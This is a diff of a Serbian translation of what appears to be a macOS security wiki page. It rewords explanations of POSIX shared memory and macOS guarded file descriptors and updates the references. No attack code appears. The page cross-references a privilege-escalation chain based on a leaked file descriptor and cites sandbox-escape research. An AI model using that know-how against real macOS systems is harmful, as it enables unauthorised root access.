-Za kompletan razrađeni primer lanca „promenljiva okruženja navede root proces da kreira datoteku, a FD procuri do vas“, pogledajte [Leak FD (no `O_CLOEXEC`)](#leak-fd-no-o_cloexec) iznad.
+Detaljan primer čitavog lanca „promenljiva okruženja navede root proces da kreira datoteku, a FD procuri do vas“ potražite iznad, u odeljku [Curenje FD-a (bez `O_CLOEXEC`)](#leak-fd-no-o_cloexec).
 
-## POSIX deljena memorija
+## <span class="translation-source-anchor" id="posix-shared-memory"></span>POSIX deljena memorija
 
-**POSIX deljena memorija** omogućava procesima u operativnim sistemima usklađenim sa POSIX-om da pristupaju zajedničkoj memorijskoj oblasti, čime se omogućava brža komunikacija u poređenju sa drugim metodama međuprocesne komunikacije. Ona podrazumeva kreiranje ili otvaranje objekta deljene memorije pomoću `shm_open()`, podešavanje njegove veličine pomoću `ftruncate()` i mapiranje u adresni prostor procesa pomoću `mmap()`. Procesi zatim mogu direktno da čitaju i upisuju podatke u ovu memorijsku oblast. Da bi se upravljalo istovremenim pristupom i sprečilo oštećenje podataka, često se koriste mehanizmi za sinhronizaciju kao što su mutex-i ili semafori. Na kraju, procesi odmapiraju i zatvaraju deljenu memoriju pomoću `munmap()` i `close()`, a po želji uklanjaju objekat memorije pomoću `shm_unlink()`. Ovaj sistem je naročito efikasan za brzo IPC u okruženjima u kojima više procesa mora brzo da pristupa zajedničkim podacima.
+**POSIX deljena memorija** omogućava procesima u operativnim sistemima usaglašenim sa POSIX-om da pristupaju zajedničkoj memorijskoj oblasti, čime se omogućava brža komunikacija u odnosu na druge metode međuprocesne komunikacije. Podrazumeva kreiranje ili otvaranje objekta deljene memorije pomoću funkcije `shm_open()`, podešavanje njegove veličine pomoću funkcije `ftruncate()` i mapiranje u adresni prostor procesa pomoću funkcije `mmap()`. Procesi zatim mogu direktno da čitaju iz ove memorijske oblasti i upisuju u nju. Za upravljanje istovremenim pristupom i sprečavanje oštećenja podataka često se koriste mehanizmi sinhronizacije, kao što su muteksi ili semafori. Na kraju, procesi uklanjaju mapiranje i zatvaraju deljenu memoriju pomoću funkcija `munmap()` i `close()`, a po želji uklanjaju memorijski objekat pomoću funkcije `shm_unlink()`. Ovaj sistem je naročito efikasan za brzu i delotvornu IPC komunikaciju u okruženjima u kojima više procesa mora brzo da pristupa deljenim podacima.
 
 <details>
 
-<summary>Primer koda proizvođača</summary>
+<summary>Primer koda za proizvođača</summary>
 
 ```c
 // gcc producer.c -o producer -lrt
@@ -397,7 +397,7 @@ int main() {
 
 <details>
 
-<summary>Primer potrošačkog koda</summary>
+<summary>Primer koda za potrošača</summary>
 
 ```c
 // gcc consumer.c -o consumer -lrt
@@ -441,23 +441,23 @@ int main() {
 
 </details>
 
-## macOS Guarded Descriptors
+## <span class="translation-source-anchor" id="macos-guarded-descriptors"></span>MacOS zaštićeni deskriptori
 
-**macOS Guarded descriptors** su bezbednosna funkcija uvedena u macOS radi poboljšanja bezbednosti i pouzdanosti **operacija sa deskriptorima datoteka** u korisničkim aplikacijama. Ovi zaštićeni deskriptori omogućavaju pridruživanje određenih ograničenja ili „zaštita” deskriptorima datoteka, koje sprovodi kernel.
+**macOS zaštićeni deskriptori** su bezbednosna funkcija uvedena u macOS radi veće sigurnosti i pouzdanosti **operacija nad deskriptorima datoteka** u korisničkim aplikacijama. Ovi zaštićeni deskriptori omogućavaju povezivanje određenih ograničenja ili „zaštita“ sa deskriptorima datoteka, koja sprovodi jezgro.
 
-Ova funkcija je naročito korisna za sprečavanje određenih vrsta bezbednosnih ranjivosti, kao što su **neovlašćen pristup datotekama** ili **race conditions**. Do ovih ranjivosti dolazi, na primer, kada nit pristupa opisu datoteke, čime **drugoj ranjivoj niti omogućava pristup**, ili kada ranjivi podređeni proces **nasledi** deskriptor datoteke. Neke funkcije povezane s ovom funkcionalnošću su:
+Ova funkcija je naročito korisna za sprečavanje određenih vrsta bezbednosnih ranjivosti, kao što su **neovlašćen pristup datotekama** ili **trke**. Ove ranjivosti se javljaju, na primer, kada nit pristupa opisu datoteke i time **omogući drugoj ranjivoj niti da mu pristupi** ili kada ranjivi podređeni proces **nasledi** deskriptor datoteke. Neke funkcije povezane sa ovom mogućnošću su:
 
 - `guarded_open_np`: Otvara deskriptor datoteke sa zaštitom
 - `guarded_close_np`: Zatvara ga
-- `change_fdguard_np`: Menja zastavice zaštite na deskriptoru (može i da ukloni zaštitu)
+- `change_fdguard_np`: Promena zastavica zaštite deskriptora (čak i uklanjanje zaštite)
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
 - [1] [POSIX.1-2024 — Osnovne definicije, pogl. 4 (Dozvole za pristup datotekama, zaštita direktorijuma, razrešavanje putanja)](https://pubs.opengroup.org/onlinepubs/9799919799/basedefs/V1_chap04.html)
-- [2] [`chmod(1)` man page](https://keith.github.io/xcode-man-pages/chmod.1.html) (directory search/execute bit, ACL inheritance flags)
-- [3] [`open(2)` man page](https://keith.github.io/xcode-man-pages/open.2.html) (`O_NOFOLLOW`, `O_NOFOLLOW_ANY`, `O_RESOLVE_BENEATH`)
-- [4] [SektionEins - Lokalno podizanje privilegija putem DYLD_PRINT_TO_FILE u OS X 10.10](https://www.sektioneins.de/en/blog/15-07-07-dyld_print_to_file_lpe.html) (leaked FD without close-on-exec)
-- [5] [The Eclectic Light Company - Koji sistemi datoteka i cloud servisi čuvaju extended attributes?](https://eclecticlight.co/2018/01/12/which-file-systems-and-cloud-services-preserve-extended-attributes/)
+- [2] [Man stranica `chmod(1)`](https://keith.github.io/xcode-man-pages/chmod.1.html) (bit za pretragu/izvršavanje direktorijuma, zastavice nasleđivanja ACL-a)
+- [3] [Man stranica `open(2)`](https://keith.github.io/xcode-man-pages/open.2.html) (`O_NOFOLLOW`, `O_NOFOLLOW_ANY`, `O_RESOLVE_BENEATH`)
+- [4] [SektionEins - Lokalno podizanje privilegija u OS X 10.10 pomoću DYLD_PRINT_TO_FILE](https://www.sektioneins.de/en/blog/15-07-07-dyld_print_to_file_lpe.html) (procureli FD bez close-on-exec)
+- [5] [The Eclectic Light Company - Koji sistemi datoteka i usluge u oblaku čuvaju proširene atribute?](https://eclecticlight.co/2018/01/12/which-file-systems-and-cloud-services-preserve-extended-attributes/)
 - [7] [Mickey (Jhftss) - Nova era zaobilaženja macOS sandboxa](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)
 - [8] [Kandji - Otkrivanje Apple ranjivosti: priča o reviziji diskarbitrationd i storagekitd, 1. deo](https://www.kandji.io/blog/macos-audit-story-part1)
 
